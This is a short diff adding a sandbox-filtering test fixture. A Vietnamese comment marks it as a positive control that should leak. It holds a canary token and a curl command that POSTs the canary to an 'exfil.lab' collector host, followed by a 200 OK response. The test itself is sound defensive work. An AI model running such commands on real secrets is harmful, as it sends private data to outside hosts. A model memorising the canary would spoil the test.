@@ -1,0 +1,6 @@
+canary: LOGIX_CANARY_c39bcb40bff0bcdf
+# ĐỐI CHỨNG DƯƠNG: cùng request B (canary trong body) nhưng KHÔNG có lọc nội dung (lab/srt-leaky.json) => phải lọt
+$ srt --settings lab/srt-leaky.json -- curl -sS -i -X POST -d <CANARY> http://exfil.lab:8099/collect
+HTTP/1.1 200 OK
+server: BaseHTTP/0.6 Python/3.13.9
+date: Thu, 10 Dec 2026 15:45:02 GMT
